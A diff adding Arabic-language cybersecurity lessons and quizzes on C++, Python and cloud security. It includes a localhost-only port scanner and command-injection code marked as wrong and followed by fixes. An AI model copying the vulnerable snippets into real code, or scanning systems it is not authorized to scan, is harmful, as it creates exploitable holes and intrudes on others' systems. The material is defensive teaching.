+<div class="note ok">اكتب أولًا الحل البسيط الصحيح، ثم قِس الأداء. لا تحاول تحسين حلقة قبل أن تعرف أنها عنق الزجاجة.</div>`},
+
+    {id:'cpp9', title:'الملفات والبايتات: قراءة PE/ELF بأمان', lvl:'a', html:`<p>أدوات التحليل تبدأ من نفس الخطوة: قراءة الملف كبايتات وتفسير الترويسات. لنقرأ أول 64 بايت ونتعرف على نوع الملف.</p>
+<pre><code>#include &lt;cstdint&gt;
+#include &lt;fstream&gt;
+#include &lt;iomanip&gt;
+#include &lt;iostream&gt;
+
+int main(int argc, char** argv) {
+    if (argc != 2) return 1;
+    std::ifstream in(argv[1], std::ios::binary);
+    unsigned char hdr[64]{};
+    in.read(reinterpret_cast&lt;char*&gt;(hdr), sizeof(hdr));
+    const auto n = in.gcount();
+
+    std::cout &lt;&lt; "read " &lt;&lt; n &lt;&lt; " bytes\\nmagic: ";
+    for (int i = 0; i &lt; 4 &amp;&amp; i &lt; n; ++i)
+        std::cout &lt;&lt; std::hex &lt;&lt; std::setw(2) &lt;&lt; std::setfill('0')
+                  &lt;&lt; static_cast&lt;int&gt;(hdr[i]);
+    std::cout &lt;&lt; '\\n';
+
+    if (hdr[0] == 0x4D &amp;&amp; hdr[1] == 0x5A)  std::cout &lt;&lt; "Windows PE (MZ)\\n";
+    if (hdr[0] == 0x7F &amp;&amp; hdr[1] == 'E')    std::cout &lt;&lt; "ELF (Linux)\\n";
+    if (hdr[0] == 0xCF &amp;&amp; hdr[1] == 0xFA)  std::cout &lt;&lt; "Mach-O 64\\n";
+    return 0;
+}</code></pre>
+<h3>قواعد قراءة ملفات غير موثوقة</h3>
+<ul><li>لا تفترض أن الملف صغير: اقرأ بحجم محدود (<code>in.read</code> بمقدار ثابت).</li>
+<li>تحقق من عدد البايتات المقروءة <code>gcount()</code> قبل تفسيرها.</li>
+<li>لا تُشغّل الملف ولا تحمّله كمكتبة أثناء التحليل.</li>
+<li>افحص كل حقل قبل استخدامه كإزاحة أو حجم.</li></ul>
+<h3>أين تذهب بعدها؟</h3>
+<p>تعلّم تنسيق PE (DOS header، NT headers، sections) أو ELF (program headers، sections). أدوات مثل <code>pefile</code> في Python أسرع للاستكشاف، لكن كتابة محلل بسيط بنفسك تعلّمك ما لا تعلّمه أي مكتبة.</p>
+<div class="note danger">تحليل البرمجيات الخبيثة الحقيقي يتم في بيئة معزولة تمامًا وبلا شبكة. لا تفتح عينات على جهازك الشخصي أبدًا.</div>`},
+
+    {id:'cpp10', title:'الشبكات: مقبس TCP وفاحص منافذ أخلاقي', lvl:'a', html:`<p>المقابس (sockets) هي جسر C++ إلى الشبكة. المثال التالي يفحص منافذ جهاز <b>تملكه</b> — لا تستخدمه على شبكة غير مصرّح لك بها.</p>
+<pre><code>#include &lt;arpa/inet.h&gt;
+#include &lt;netdb.h&gt;
+#include &lt;sys/socket.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;iostream&gt;
+
+bool port_open(const char* host, int port, int timeout_ms = 400) {
+    int fd = ::socket(AF_INET, SOCK_STREAM, 0);
+    if (fd &lt; 0) return false;
+
+    timeval tv{ timeout_ms / 1000, (timeout_ms % 1000) * 1000 };
+    ::setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &amp;tv, sizeof(tv));
+    ::setsockopt(fd, SOL_SOCKET, SO_SNDTIMEO, &amp;tv, sizeof(tv));
+
+    sockaddr_in addr{};
+    addr.sin_family = AF_INET;
+    addr.sin_port = htons(static_cast&lt;std::uint16_t&gt;(port));
+    ::inet_pton(AF_INET, host, &amp;addr.sin_addr);
+
+    bool ok = ::connect(fd, reinterpret_cast&lt;sockaddr*&gt;(&amp;addr), sizeof(addr)) == 0;
+    ::close(fd);
+    return ok;
+}
+
+int main() {
+    const char* host = "127.0.0.1";
+    for (int p : {22, 80, 443, 3306, 8080}) {
+        if (port_open(host, p)) std::cout &lt;&lt; p &lt;&lt; " open\\n";
+    }
+}</code></pre>
+<h3>ماذا يجب أن تلاحظ؟</h3>
+<ul><li><b>Timeout:</b> بدون مهلة، سيتوقف الفحص عند أول منفذ مفلتر.</li>
+<li><b>إغلاق المقبس:</b> دائمًا <code>close</code> — وإلا نفدت الموارد (file descriptors).</li>
+<li><b>الأخلاق:</b> الفحص على أجهزة الآخرين جريمة في معظم الدول.</li>
+</ul>
+<h3>النسخة الأمنية من الأداة</h3>
+<pre><code>if (argc != 2) { std::cerr &lt;&lt; "usage: scan &lt;ip-you-own&gt;\\n"; return 1; }
+if (std::string(argv[1]) != "127.0.0.1") {
+    std::cerr &lt;&lt; "only localhost allowed in this demo\\n";
+    return 1;
+}</code></pre>
+<div class="note warn">عند بناء أدوات فعلية: أضف حدًا أقصى للمنافذ، وسجلًا واضحًا، وتحققًا من النطاق المسموح به قبل أي اتصال.</div>`},
+
+    {id:'cpp11', title:'أمن الكود: الأخطاء الشائعة وكيف تتجنبها', lvl:'a', html:`<p>حتى الكود الصحيح وظيفيًا قد يكون ثغرة. هذه أخطر الفئات في C++:</p>
+<h3>1) Format String</h3>
+<pre><code>// خطأ: إن كان input يحتوي %s سيفسد الذاكرة
+printf(input);
+
+// صحيح
+std::cout &lt;&lt; input;
+// أو
+printf("%s", input);</code></pre>
+<h3>2) Command Injection</h3>
+<pre><code>// خطأ
+std::system(("ping " + user_input).c_str());
+
+// صحيح: لا تمرر مدخلات المستخدم إلى shell
+// استخدم execvp مع مصفوفة وسائط منفصلة
+char* args[] = { (char*)"ping", (char*)"-c", (char*)"1", user_host, nullptr };
+execvp("ping", args);</code></pre>
+<h3>3) Integer Overflow في الحسابات</h3>
+<p>تحقق دائمًا قبل الضرب: <code>if (a != 0 &amp;&amp; b &gt; MAX / a)</code>. واستخدم <code>-fsanitize=unsigned-integer-overflow</code> أثناء الاختبار.</p>
+<h3>4) Time-of-Check to Time-of-Use (TOCTOU)</h3>
+<p>لا تفحص ملفًا ثم تفتحه متأخرًا — قد يتغير بين الخطوتين. افتح أولًا ثم افحص الواصف نفسه.</p>
+<h3>5) أسرار داخل الكود</h3>
+<p>مفاتيح API وكلمات المرور لا تُكتب في المصدر أبدًا. استخدم متغيرات بيئة أو مدير أسرار، وأضف الملفات الحساسة إلى <code>.gitignore</code>.</p>
+<h3>طبقات الحماية على مستوى النظام</h3>
+<table><tr><th>الحماية</th><th>ما تفعله</th></tr>
+<tr><td>ASLR</td><td>عشوائية عناوين الذاكرة لتصعيب الاستغلال.</td></tr>
+<tr><td>DEP / NX</td><td>منع تنفيذ الكود من مناطق البيانات.</td></tr>
+<tr><td>Stack Canary</td><td>كشف تجاوز المخزن قبل عودة الدالة.</td></tr>
+<tr><td>CFI</td><td>التحقق من أهداف الاستدعاء غير المباشر.</td></tr></table>
+<div class="note ok">لا تحفظ القائمة — افهم المبدأ: <b>قلّل الثقة في المدخلات، وحُدّ من الصلاحيات، وافترض أن كل حدّ قد يُتجاوز</b>.</div>`},
+
+    {id:'cpp12', title:'التصحيح والاختبار: gdb وSanitizers', lvl:'a', html:`<p>لن تجد ثغرة بالقراءة وحدها. الأدوات تكشف ما يخفيه التشغيل العادي.</p>
+<h3>AddressSanitizer — أهم أداة</h3>
+<pre><code>g++ -std=c++20 -g -fsanitize=address,undefined -fno-omit-frame-pointer app.cpp -o app
+./app</code></pre>
+<p>يكشف: تجاوز المخازن، Use-After-Free، تسريب الذاكرة، والفيض غير المعرّف — مع سطر الكود المسؤول بالضبط.</p>
+<h3>gdb في خمس دقائق</h3>
+<pre><code>g++ -g -O0 app.cpp -o app
+gdb ./app
+(gdb) run
+(gdb) bt            # تتبع الاستدعاءات عند الانهيار
+(gdb) frame 2       # الانتقال لإطار محدد
+(gdb) print buf     # فحص متغير
+(gdb) x/32xb buf    # فحص 32 بايت
+(gdb) break main
+(gdb) next / step / continue</code></pre>
+<h3>اختبارات آلية بسيطة</h3>
+<pre><code>#define CHECK(cond) do { \\\n    if (!(cond)) { std::cerr &lt;&lt; "FAIL: " #cond "\\n"; return 1; } \\\n} while (0)
+
+int main() {
+    CHECK(safe_add(1, 2, out) &amp;&amp; out == 3);
+    CHECK(port_open("127.0.0.1", 1) == false);
+    std::cout &lt;&lt; "all tests passed\\n";
+}</code></pre>
+<h3>سير عمل احترافي</h3>
+<ol><li>اكتب الكود مع تحذيرات صارمة.</li>
+<li>شغّل الاختبارات مع ASan/UBSan.</li>
+<li>شغّل أداة تحليل ثابت مثل <code>clang-tidy</code> أو <code>cppcheck</code>.</li>
+<li>راجع الكود بعين «كيف أستغل هذا؟» قبل أن تنشره.</li></ol>
+<div class="note blue">هذه العقلية — الهجوم على كودك قبل غيرك — هي الفرق بين مبرمج ومهندس أمن.</div>`}
+  ],
+  quiz:[
+    {q:'ما الميزة الأساسية التي تجعل C++ شائعة في أدوات الأمن؟', o:['سهولة التعلم','التحكم المباشر بالذاكرة والأداء العالي','عدم الحاجة إلى مترجم'], a:1, e:'التحكم بالذاكرة والأداء هما السبب: أدوات التحليل تحتاج قراءة بايتات بدقة وسرعة عالية.'},
+    {q:'أي راية ترجمة تكشف معظم الأخطاء المنطقية؟', o:['-O2','-Wall -Wextra','-shared'], a:1, e:'-Wall -Wextra تُفعّل تحذيرات المترجم التي تكشف متغيرات غير مستخدمة ومقارنات مشبوهة وغيرها.'},
+    {q:'لماذا تُعد المقارنة pos + len > size خطيرة؟', o:['لأنها بطيئة','لأن الجمع قد يفيض فيصبح الناتج صغيرًا','لأنها غير مسموحة في C++'], a:1, e:'فيضان الأعداد غير المؤشرة قد يجعل pos+len صغيرًا فيمر الفحص. الصحيح pos > size - len.'},
+    {q:'ما المشكلة في إعادة مؤشر إلى متغير محلي؟', o:['لا مشكلة','المتغير يعيش في stack ويُدمَّر بعد عودة الدالة','المؤشر يصبح const'], a:1, e:'عنوان المتغير المحلي غير صالح بعد خروج الدالة، واستخدامه سلوك غير معرّف.'},
+    {q:'ما مبدأ RAII؟', o:['تحرير الموارد تلقائيًا عند خروج الكائن من النطاق','تشغيل الكود على GPU','تشفير الموارد'], a:0, e:'RAII يربط عمر المورد (ذاكرة، ملف، مقبس) بعمر الكائن، فيُحرَّر تلقائيًا ويُمنع التسريب.'},
+    {q:'أي أداة تمنع Buffer Overflow في C++؟', o:['strcpy','std::string وstd::snprintf مع حجم','sprintf'], a:1, e:'std::string تدير الحجم تلقائيًا، وsnprintf تحدّ الكتابة بحجم المخزن وتضمن إنهاء NULL.'},
+    {q:'ماذا يعني Use-After-Free؟', o:['استخدام ذاكرة بعد تحريرها','تحرير الذاكرة مرتين','نسيان تحرير الذاكرة'], a:0, e:'استخدام مؤشر بعد delete/free سلوك غير معرّف وقد يسمح للمهاجم بالتحكم بالبيانات.'},
+    {q:'لماذا نستخدم const reference في وسائط الدوال؟', o:['لتجنب النسخ ومنع التعديل غير المقصود','لأنها أسرع من القيمة دائمًا','لأنها تلغي الحاجة للمؤشرات'], a:0, e:'const&amp; تمرر الكائن دون نسخ مع ضمان عدم تعديله، وهي القاعدة في تمرير النصوص والحاويات.'},
+    {q:'ما أفضل حاوية لعدّ تكرار عنوان IP؟', o:['std::vector','std::map أو unordered_map','char[64]'], a:1, e:'الخريطة تربط كل IP بعدّاده مباشرة، والـ unordered_map أسرع متوسطًا.'},
+    {q:'ما البايتان الأولان لملف ELF؟', o:['MZ','0x7F 0x45 (\\x7fELF)','PK'], a:1, e:'ملفات لينكس التنفيذية تبدأ بـ 0x7F ثم "ELF"، بينما MZ خاصة بـ Windows PE.'},
+    {q:'لماذا نضع timeout عند فحص منافذ TCP؟', o:['لتقليل استهلاك الذاكرة','لأن المنافذ المفلترة قد تعلق الاتصال طويلًا','لأن TCP لا يدعم الانتظار'], a:1, e:'بدون مهلة، ينتظر connect طويلًا على المنافذ المفلترة فيتوقف الفحص.'},
+    {q:'ما خطر تمرير مدخلات المستخدم إلى std::system؟', o:['لا خطر','Command Injection عبر shell','يزيد سرعة البرنامج'], a:1, e:'الشل يفسّر الرموز مثل ; و| و&& فيُنفّذ أوامر إضافية. استخدم execvp بمصفوفة وسائط.'},
+    {q:'ماذا تكشف AddressSanitizer؟', o:['التجاوزات واستخدام الذاكرة بعد تحريرها والتسريبات','أخطاء الإملاء','ثغرات SQL'], a:0, e:'ASan يراقب الذاكرة وقت التشغيل ويحدد سطر الكود المسؤول عن الوصول غير الصالح.'},
+    {q:'ما وظيفة Stack Canary؟', o:['تشفير الـ stack','كشف تجاوز المخزن قبل عودة الدالة','تسريع البرنامج'], a:1, e:'قيمة عشوائية تُوضع قبل عنوان العودة؛ تغيّرها يعني تجاوزًا فيُنهي البرنامج العملية.'},
+    {q:'ما القاعدة الأمنية الأهم عند التعامل مع مدخلات الشبكة؟', o:['التحقق من الحجم والنوع قبل الاستخدام','الثقة لأن المصدر معروف','تحويلها إلى نص'], a:0, e:'كل مدخل خارجي غير موثوق: افحص الطول والنوع والمدى قبل أي نسخ أو حساب.'}
+  ]
+});
+
+
+/* وحدة Python للأمن السيبراني — الأتمتة والتحليل السريع */
+UNITS.push({
+  id:'python', icon:'🐍', title:'Python للأمن السيبراني', desc:'أتمتة المهام، تحليل السجلات، فحص الويب، وكتابة أدوات صغيرة بسرعة',
+  lessons:[
+    {id:'py1', title:'لماذا Python لغة الأمن الأولى؟', lvl:'m', html:`<p>إذا كانت C++ لغة «الأدوات الثقيلة»، فإن <b>Python</b> هي لغة «الأتمتة السريعة». أغلب فرق الأمن تكتب سكربتاتها اليومية بها لأنها تنجز في 20 سطرًا ما يحتاج في لغات أخرى 200.</p>
+<h3>أين تُستخدم فعليًا؟</h3>
+<ul><li><b>SOC:</b> تحليل سجلات، تجميع تنبيهات، إثراء مؤشرات IOC.</li>
+<li><b>اختبار الاختراق:</b> استكشاف، أتمتة طلبات، معالجة نتائج الأدوات.</li>
+<li><b>الاستجابة للحوادث:</b> جمع الأدلة، فحص العمليات، مقارنة بصمات الملفات.</li>
+<li><b>الهندسة العكسية والتحليل:</b> مكتبات مثل <code>pefile</code> و<code>capstone</code>.</li></ul>
+<h3>المكتبات التي ستحتاجها</h3>
+<table><tr><th>المكتبة</th><th>الوظيفة</th></tr>
+<tr><td><code>requests</code></td><td>طلبات HTTP برمجيًا.</td></tr>
+<tr><td><code>socket</code></td><td>مقابس شبكة منخفضة المستوى.</td></tr>
+<tr><td><code>hashlib</code></td><td>بصمات MD5/SHA-1/SHA-256.</td></tr>
+<tr><td><code>re</code></td><td>تعبيرات نمطية لاستخراج البيانات.</td></tr>
+<tr><td><code>scapy</code></td><td>بناء وتحليل الحزم.</td></tr>
+<tr><td><code>python-nmap</code></td><td>واجهة لأداة Nmap.</td></tr></table>
+<div class="note blue">ثبّت دائمًا داخل بيئة افتراضية: <code>python -m venv .venv</code> ثم <code>source .venv/bin/activate</code> — لا تلوّث نظامك بمكتبات متعارضة.</div>`},
+
+    {id:'py2', title:'الأساسيات في درس واحد', lvl:'m', html:`<p>لنرَ فقط ما تحتاجه فعليًا لبدء كتابة أدوات.</p>
+<h3>المتغيرات والأنواع</h3>
+<pre><code>host = "example.com"      # str
+port = 443                # int
+ratio = 0.75              # float
+alive = True              # bool
+ports = [22, 80, 443]     # list
+seen = {"10.0.0.1", "10.0.0.2"}  # set
+info = {"ip": "10.0.0.1", "os": "linux"}  # dict</code></pre>
+<h3>الشروط والحلقات</h3>
+<pre><code>for p in ports:
+    if p &lt; 1024:
+        print(f"{p} privileged")
+    else:
+        print(f"{p} high port")
+
+while True:
+    answer = input("continue? [y/n] ")
+    if answer.lower() != "y":
+        break</code></pre>
+<h3>الدوال</h3>
+<pre><code>def is_private(ip: str) -&gt; bool:
+    return ip.startswith(("10.", "192.168.", "172.16."))
+
+print(is_private("192.168.1.5"))   # True</code></pre>
+<h3>معالجة الأخطاء</h3>
+<pre><code>try:
+    with open("access.log", encoding="utf-8") as f:
+        lines = f.readlines()
+except FileNotFoundError:
+    print("log not found")
+except PermissionError:
+    print("no permission")</code></pre>
+<div class="note ok">اكتب أسماء واضحة وتلميحات أنواع (type hints). سكربتك الأمني قد يقرأه زميل في مناوبة ليلية — الوضوح جزء من الأمان.</div>`},
+
+    {id:'py3', title:'تحليل السجلات بـ re وcollections', lvl:'i', html:`<p>السجلات هي كنز التحقيق. المهمة: استخرج IPs، اعدّ التكرار، واعرض المشبوه.</p>
+<h3>استخراج عناوين IP</h3>
+<pre><code>import re
+from collections import Counter
+
+IP_RE = re.compile(r"\b(?:\d{1,3}\.){3}\d{1,3}\b")
+
+def top_ips(path: str, n: int = 5):
+    counts = Counter()
+    with open(path, encoding="utf-8", errors="replace") as f:
+        for line in f:
+            for ip in IP_RE.findall(line):
+                parts = [int(x) for x in ip.split(".")]
+                if all(0 &lt;= p &lt;= 255 for p in parts):
+                    counts[ip] += 1
+    return counts.most_common(n)</code></pre>
+<h3>البحث عن محاولات فاشلة</h3>
+<pre><code>def failed_auth(path: str):
+    hits = []
+    with open(path, encoding="utf-8", errors="replace") as f:
+        for lineno, line in enumerate(f, 1):
+            if re.search(r"failed|denied|invalid user", line, re.I):
+                hits.append((lineno, line.strip()))
+    return hits</code></pre>
+<h3>لماذا التحقق من الأوكتيتات؟</h3>
+<p>تعبير <code>\\d{1,3}</code> يقبل <code>999.999.999.999</code>. التحقق من المدى يمنع النتائج الكاذبة ويمنع أخطاء لاحقة عند استخدام القيمة.</p>
+<div class="note warn">لا تحمّل ملف سجل ضخمًا كاملًا في الذاكرة. اقرأه سطرًا بسطر — سجلات الخوادم قد تبلغ جيجابايتات.</div>`},
+
+    {id:'py4', title:'فحص HTTP وترويسات الأمان', lvl:'i', html:`<p>أداة صغيرة تقرأ ترويسات الأمان لموقع <b>تملكه</b> أو مصرّح لك بفحصه.</p>
+<pre><code>import requests
+
+HEADERS = [
+    "Content-Security-Policy",
+    "Strict-Transport-Security",
+    "X-Frame-Options",
+    "X-Content-Type-Options",
+    "Referrer-Policy",
+]
+
+def audit(url: str) -&gt; None:
+    try:
+        r = requests.get(url, timeout=8, allow_redirects=True)
+    except requests.RequestException as exc:
+        print("error:", exc)
+        return
+
+    print(f"status: {r.status_code}  final: {r.url}")
+    print(f"server: {r.headers.get('Server', 'hidden')}")
+    for name in HEADERS:
+        value = r.headers.get(name)
+        mark = "OK  " if value else "MISS"
+        print(f"[{mark}] {name}: {value or '-'}")
+
+    if "text/html" in r.headers.get("Content-Type", ""):
+        print("html bytes:", len(r.content))</code></pre>
+<h3>مبادئ مهمة</h3>
+<ul><li><code>timeout</code> إلزامي — لا تترك الطلب معلقًا.</li>
+<li>لا تُرسل بيانات حساسة إلى موقع لا تثق به.</li>
+<li>تحقق من <code>r.url</code> النهائي: قد يحوّلك إلى نطاق آخر.</li>
+<li>احترم <code>robots.txt</code> وأي اتفاقية فحص.</li></ul>
+<h3>أتمتة أكثر من هدف</h3>
+<pre><code>targets = ["https://a.example", "https://b.example"]
+for t in targets:
+    print("=" * 50)
+    audit(t)</code></pre>
+<div class="note danger">الفحص الآلي المكثف على نطاق لا تملكه قد يُعد هجوم حرمان خدمة ويعرّضك للمساءلة. القاعدة: تصريح مكتوب ونطاق محدد.</div>`},
+
+    {id:'py5', title:'المقابس والبصمات: أدوات محلية', lvl:'i', html:`<p>المقابس في Python سهلة، لكن الانضباط نفسه مطلوب.</p>
+<h3>فحص منفذ محلي بمهلة</h3>
+<pre><code>import socket
+
+def port_open(host: str, port: int, timeout: float = 0.4) -&gt; bool:
+    try:
+        with socket.create_connection((host, port), timeout=timeout):
+            return True
+    except (socket.timeout, ConnectionRefusedError, OSError):
+        return False
+
+if __name__ == "__main__":
+    for p in (22, 80, 443, 3306, 8080):
+        print(p, "open" if port_open("127.0.0.1", p) else "closed")</code></pre>
+<h3>بصمات الملفات</h3>
+<pre><code>import hashlib
+
+def sha256_file(path: str, chunk: int = 65536) -&gt; str:
+    h = hashlib.sha256()
+    with open(path, "rb") as f:
+        while block := f.read(chunk):
+            h.update(block)
+    return h.hexdigest()</code></pre>
+<p>لاحظ <code>walrus :=</code> الذي يقرأ ويكتب الشرط في سطر واحد، وقراءة الملف على دفعات بدل تحميله كاملًا.</p>
+<h3>استخدام البصمة</h3>
+<ul><li>مقارنة نسخة احتياطية بنسختها الأصلية.</li>
+<li>مطابقة ملف مع قاعدة بصمات البرمجيات الخبيثة (VirusTotal API).</li>
+<li>كشف تعديل ملفات النظام (File Integrity Monitoring).</li></ul>
+<div class="note blue">SHA-256 هو الافتراضي. MD5 ما زال مستخدمًا في بعض قواعد البيانات القديمة، لكنه ليس آمنًا ضد التصادم — لا تستخدمه لإثبات السلامة.</div>`},
+
+    {id:'py6', title:'أتمتة OSINT بأخلاق', lvl:'a', html:`<p>OSINT يعني معلومات من مصادر عامة. الأتمتة تسرّع الجمع، لكن المسؤولية الأخلاقية تبقى عليك.</p>
+<h3>مثال: التحقق من ظهور بريد في اختراق</h3>
+<pre><code>import requests
+
+def pwned(email: str) -&gt; int:
+    url = f"https://haveibeenpwned.com/api/v3/breachedaccount/{email}"
+    r = requests.get(url, headers={"User-Agent": "academy-lab"}, timeout=10)
+    if r.status_code == 404:
+        return 0
+    if r.status_code == 200:
+        return len(r.json())
+    r.raise_for_status()
+    return -1</code></pre>
+<p>هذه الواجهة تتطلب أحيانًا مفتاح API. لاحظ احترام رمز الحالة بدل افتراض النجاح.</p>
+<h3>قواعد أساسية</h3>
+<ul><li>لا تجمع بيانات عن أشخاص دون سبب مشروع أو إذن.</li>
+<li>احترم حدود الخدمة (rate limits) — أضف <code>time.sleep</code> بين الطلبات.</li>
+<li>خزّن أقل قدر ممكن من البيانات، واحذفها بعد الانتهاء.</li>
+<li>لا تخلط بين «متاح للجميع» و«مسموح أخلاقيًا بجمعه».</li></ul>
+<h3>تنظيم النتائج</h3>
+<pre><code>import json
+report = {"target": "example.com", "subdomains": ["a.example.com"]}
+with open("report.json", "w", encoding="utf-8") as f:
+    json.dump(report, f, ensure_ascii=False, indent=2)</code></pre>
+<div class="note warn">إذا كان هدفك شخصًا، فتوقف. OSINT المشروع في الأكاديمية هو فحص <b>بصمتك الرقمية أنت</b> أو نطاق مؤسسة تملكها أو مصرّح لك بفحصه.</div>`},
+
+    {id:'py7', title:'كتابة كود Python آمن', lvl:'a', html:`<p>السكربت الأمني الذي يحتوي ثغرة هو مفارقة خطيرة. هذه أهم القواعد:</p>
+<h3>1) لا تمرر مدخلات إلى shell</h3>
+<pre><code>import subprocess
+
+# خطأ — command injection
+subprocess.run(f"ping -c 1 {host}", shell=True)
+
+# صحيح
+subprocess.run(["ping", "-c", "1", host], check=False, timeout=5)</code></pre>
+<h3>2) الأسرار خارج الكود</h3>
+<pre><code>import os
+API_KEY = os.environ.get("API_KEY")
+if not API_KEY:
+    raise SystemExit("set API_KEY in the environment")</code></pre>
+<h3>3) عشوائية آمنة</h3>
+<pre><code>import secrets
+token = secrets.token_urlsafe(32)   # وليس random</code></pre>
+<p>مكتبة <code>random</code> ليست آمنة تشفيريًا؛ استخدم <code>secrets</code> للرموز وكلمات المرور المؤقتة.</p>
+<h3>4) تحقق من المسارات</h3>
+<pre><code>from pathlib import Path
+
+base = Path("/srv/reports").resolve()
+target = (base / user_name).resolve()
+if base not in target.parents:
+    raise ValueError("path traversal attempt")</code></pre>
+<h3>5) فحص التبعيات</h3>
+<pre><code>pip install bandit pip-audit
+bandit -r .
+pip-audit</code></pre>
+<p><code>bandit</code> يفحص كودك، و<code>pip-audit</code> يفحص مكتباتك ضد الثغرات المعروفة.</p>
+<div class="note ok">قائمة مراجعة سريعة قبل تشغيل أي سكربت: من يوفّر المدخلات؟ ماذا يحدث لو كانت خبيثة؟ ما أسوأ شيء يمكن أن يفعله السكربت بصلاحياتي الحالية؟</div>`}
+  ],
+  quiz:[
+    {q:'لماذا تُفضّل Python في مهام SOC اليومية؟', o:['لأنها أسرع لغة تنفيذًا','لأنها سريعة الكتابة وغنية بالمكتبات','لأنها تعمل بلا مترجم'], a:1, e:'سرعة التطوير والمكتبات الجاهزة تجعلها مثالية للأتمتة وتحليل السجلات.'},
+    {q:'ما أفضل طريقة لقراءة ملف سجل ضخم؟', o:['readlines كاملة','سطرًا بسطر داخل حلقة','تحويله إلى JSON'], a:1, e:'القراءة سطرًا بسطر تحافظ على الذاكرة ثابتة مهما كبر الملف.'},
+    {q:'لماذا نتحقق من أن كل أوكتيت في IP بين 0 و255؟', o:['لتسريع الكود','لأن التعبير النمطي وحده قد يقبل 999','لأن Python ترفض الأرقام الكبيرة'], a:1, e:'\\d{1,3} يقبل قيمًا غير صالحة، والتحقق يمنع نتائج كاذبة وأخطاء لاحقة.'},
+    {q:'ما وظيفة timeout في requests؟', o:['إلغاء الطلب إن لم يستجب الخادم','تشفير الطلب','تغيير الترويسات'], a:0, e:'بدون مهلة قد يتعلق السكربت إلى ما لا نهاية على خادم لا يستجيب.'},
+    {q:'أي ترويسة تمنع تضمين موقعك داخل iframe؟', o:['X-Frame-Options','Content-Type','Accept-Encoding'], a:0, e:'X-Frame-Options (أو frame-ancestors في CSP) تمنع Clickjacking.'},
+    {q:'لماذا نستخدم secrets بدل random للرموز؟', o:['لأنها أسرع','لأنها مولّد عشوائي آمن تشفيريًا','لأن random محذوفة'], a:1, e:'random غير آمن تشفيريًا ويمكن التنبؤ بمخرجاته؛ secrets مصممة لهذا الغرض.'},
+    {q:'ما خطر subprocess مع shell=True؟', o:['لا خطر','تنفيذ أوامر إضافية عبر مدخلات المستخدم','زيادة استهلاك الذاكرة'], a:1, e:'الصدفة تفسّر ; و& و|، فتصبح المدخلات أوامر جديدة. استخدم قائمة وسائط بلا shell.'},
+    {q:'كيف نمنع Path Traversal عند بناء مسار من مدخل؟', o:['بحذف النقاط فقط','بتوحيد المسار والتحقق من بقائه داخل المجلد المسموح','بتحويله إلى int'], a:1, e:'resolve ثم التأكد من أن المجلد الأساسي ضمن الآباء يمنع الخروج إلى مسارات أخرى.'},
+    {q:'ما فائدة قراءة ملف على دفعات عند حساب البصمة؟', o:['توفير الذاكرة للملفات الكبيرة','زيادة دقة SHA-256','تسريع الشبكة'], a:0, e:'القراءة على chunks تحافظ على استهلاك ذاكرة منخفض مهما كان حجم الملف.'},
+    {q:'ما أداة تفحص كود Python بحثًا عن أنماط غير آمنة؟', o:['bandit','nmap','wireshark'], a:0, e:'bandit محلل ثابت مخصص لأنماط الكود غير الآمن في Python.'},
+    {q:'ما القاعدة الأخلاقية الأولى في OSINT؟', o:['جمع أكبر قدر من البيانات','وجود سبب مشروع وتصريح وعدم الإضرار','استخدام أدوات مدفوعة'], a:1, e:'المعلومات العامة لا تعني أن جمعها عن أي شخص مسموح؛ الضرر والخصوصية قبل أي شيء.'},
+    {q:'لماذا نضيف rate limiting عند أتمتة الطلبات؟', o:['لتجنب حظر الخدمة واحترام شروطها','لأن Python تفرضه','لتقليل حجم الكود'], a:0, e:'الطلبات السريعة قد تُعد إساءة استخدام أو هجوم حرمان خدمة، وتُحظر حسابك.'}
+  ]
+});
+
+
+/* وحدة الأمن السحابي وDevSecOps */
+UNITS.push({
+  id:'cloud', icon:'☁️', title:'الأمن السحابي وDevSecOps', desc:'المسؤولية المشتركة، IAM، تخزين مكشوف، حاويات، وسلسلة توريد آمنة',
+  lessons:[
+    {id:'cl1', title:'نموذج المسؤولية المشتركة', lvl:'m', html:`<p>أول سؤال في أي نقاش سحابي: <b>من يحمي ماذا؟</b> الإجابة تختلف بحسب نوع الخدمة.</p>
+<table><tr><th>النموذج</th><th>المزوّد يحمي</th><th>أنت تحمي</th></tr>
+<tr><td>IaaS (خادم افتراضي)</td><td>المراكز، العتاد، الشبكة الفيزيائية</td><td>نظام التشغيل، التحديثات، التطبيق، البيانات</td></tr>
+<tr><td>PaaS (منصة)</td><td>النظام والتشغيل والمنصة</td><td>الكود، الإعدادات، البيانات والصلاحيات</td></tr>
+<tr><td>SaaS (بريد/تخزين)</td><td>كل البنية والتطبيق</td><td>الحسابات، المشاركة، البيانات، MFA</td></tr></table>
+<h3>الخطأ الشهير</h3>
+<p>«السحابة آمنة، إذن بياناتنا آمنة». لا — السحابة تنقل <b>مسؤولية التشغيل</b>، لا مسؤولية الإعداد. أغلب حوادث السحابة ليست اختراقًا للبنية التحتية، بل إعداد خاطئ من العميل: مخزن عام، صلاحيات واسعة، مفتاح مسرّب.</p>
+<h3>أسئلة قبل نشر أي خدمة</h3>
+<ul><li>ما البيانات التي ستُخزَّن؟ ومن يستطيع قراءتها؟</li>
+<li>هل التشفير مفعّل أثناء النقل وفي السكون؟</li>
+<li>من يملك المفاتيح؟ (أنت أم المزوّد؟)</li>
+<li>ما خطة النسخ الاحتياطي والاستعادة؟</li>
+<li>هل السجلات مفعّلة ومحمية من الحذف؟</li></ul>
+<div class="note blue">قاعدة عملية: افترض أن كل خدمة جديدة «مكشوفة للإنترنت» حتى تثبت العكس بإعداد صريح.</div>`},
+
+    {id:'cl2', title:'IAM: الهوية والصلاحيات', lvl:'m', html:`<p><b>IAM</b> (إدارة الهوية والوصول) هو خط الدفاع الأول في السحابة. أغلب الاختراقات لا تكسر التشفير — تستخدم صلاحية موجودة.</p>
+<h3>مبادئ أربعة</h3>
+<ol><li><b>الحد الأدنى من الصلاحيات:</b> أعطِ ما تحتاجه المهمة فقط، لا أكثر.</li>
+<li><b>الفصل بين الأدوار:</b> من ينشر لا يملك صلاحية حذف قواعد البيانات.</li>
+<li><b>MFA إلزامي:</b> خصوصًا لحساب الجذر/المالك.</li>
+<li><b>مفاتيح قصيرة العمر:</b> الأدوار المؤقتة أفضل من مفاتيح دائمة.</li></ol>
+<h3>مثال سياسة قراءة فقط (AWS-like)</h3>
+<pre><code>{
+  "Version": "2012-10-17",
+  "Statement": [{
+    "Effect": "Allow",
+    "Action": ["s3:GetObject", "s3:ListBucket"],
+    "Resource": [
